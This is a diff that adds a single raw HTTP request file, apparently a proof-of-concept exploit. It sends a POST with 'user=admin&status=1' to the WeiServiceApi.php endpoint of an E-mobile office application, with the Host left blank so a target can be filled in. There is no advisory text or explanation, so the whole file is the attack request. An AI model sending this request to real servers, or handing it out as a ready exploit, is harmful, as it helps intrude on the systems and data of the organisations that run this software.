@@ -1,0 +1,8 @@
+POST /E-mobile/App/Weixin/WeiServiceApi.php?a=other HTTP/1.1
+Host: 
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 19
+User-Agent: Mozilla/5.0 (Windows NT 6.3; Trident/7.0; rv 11.0) like Gecko
+Accept-Encoding: gzip
+
+user=admin&status=1
